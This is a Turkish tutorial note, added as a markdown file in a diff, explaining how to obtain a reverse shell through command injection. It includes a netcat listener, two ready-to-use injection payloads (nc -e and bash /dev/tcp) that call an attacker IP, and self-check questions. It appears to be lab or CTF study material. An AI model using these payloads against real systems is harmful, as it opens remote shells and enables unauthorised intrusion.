@@ -1,0 +1,81 @@
+# Command Injection ile Reverse Shell Almak
+
+> **Tek cümlede:** Hedef sistemde çalışan bir kabuk, saldırganın dinlediği makineye bağlanır; saldırgan artık o kabuğu kullanabilir.
+
+## 1. Mantık
+
+```
+Saldırgan: dinleyici başlatır (nc -lvp 4444)
+      ↓
+Hedef: payload ile kabuk açar ve saldırgana bağlanır
+      ↓
+Saldırgan: bağlantıyı alır, komut çalıştırır
+```
+
+- **Bind shell** ile farkı: Bind shell'de saldırgan hedefe bağlanır. Reverse shell'de **hedef saldırgana** bağlanır — bu yüzden güvenlik duvarının "giden" bağlantıları engellememesi avantaj yaratır.
+
+## 2. Dinleyici kurmak (netcat)
+
+```bash
+nc -lvp 4444
+```
+
+| Parametre | Görevi |
+|---|---|
+| `-l` | Dinleme moduna geçer |
+| `-v` | Ayrıntılı çıktı verir |
+| `-p 4444` | Belirtilen portu dinler |
+
+## 3. Payload 1: netcat ile
+
+```
+; nc -e /bin/bash 172.20.1.145 4444
+```
+
+| Parça | Görevi |
+|---|---|
+| `;` | Önceki komuttan sonra çalıştırır |
+| `nc` | Netcat aracı |
+| `-e /bin/bash` | Bağlantı kurulunca shell olarak bash kullanılır |
+| `172.20.1.145` | Saldırganın dinleyen IP'si |
+| `4444` | Dinlenen port |
+
+Bağlantı kurulunca dinleyicide `Ncat: Connection from ...` görülür, ardından `ls`, `whoami`, `hostname` gibi komutlar çalıştırılabilir.
+
+## 4. Payload 2: bash ile (netcat gerektirmez)
+
+```bash
+; bash -c 'bash -i >& /dev/tcp/172.20.1.145/4444 0>&1'
+```
+
+| Parça | Görevi |
+|---|---|
+| `bash -i` | Etkileşimli bash kabuğu açar |
+| `>& /dev/tcp/IP/PORT` | stdout ve stderr'i bağlantıya yönlendirir |
+| `0>&1` | stdin'i de aynı bağlantıya yönlendirir |
+
+## 5. Diğer dillerde reverse shell
+
+Mantık aynı: soket aç → bağlan → giriş/çıkışı soketle değiştir → shell çalıştır.
+
+| Dil | Notu |
+|---|---|
+| Python | `socket` + `subprocess` ile aynı mantık |
+| Perl | `Socket` modülüyle |
+| PHP | `exec()` içinde bash payload'ı çağırır |
+| Ruby | `TCPSocket` ile |
+| PowerShell | `.NET` soket sınıflarıyla, Windows hedefler için |
+| Java | `Runtime.exec()` ile `/dev/tcp` kullanır |
+
+Payload üretmek için **revshells.com** gibi araçlar IP/port girilerek hazır payload üretir.
+
+> **Belgede olmayan ek notlar:**
+> - `/dev/tcp` özelliği her shell'de yoktur (ör. `dash`, `sh`); bu yüzden bash payload'ı her yerde çalışmayabilir.
+> - Reverse shell genelde **TTY değildir** (komut geçmişi, Ctrl+C gibi özellikler çalışmaz); bu "stabilize etme" denen ayrı bir konudur.
+> - Bu teknikler yalnızca **izinli test ortamlarında** (lab, CTF, yazılı yetki) kullanılmalıdır; yetkisiz bir sisteme bağlanmak suçtur.
+
+## 6. Kendini yokla
+1. Dinleyiciyi başlatmadan payload'ı gönderirsen ne olur?
+2. `-e /bin/bash` destekleyen bir `nc` sürümü yoksa (ör. bazı Debian paketlerinde kapalı), payload 2'yi tercih etmenin nedeni ne olur?
+3. Saldırgan makinesinin IP'si `172.20.1.145` yerine `127.0.0.1` olsaydı ne olurdu? Bu senaryo gerçek bir saldırıda mantıklı mı?
+4. Hedef, giden bağlantılara izin vermeyen bir güvenlik duvarının arkasındaysa reverse shell neden işe yaramayabilir?
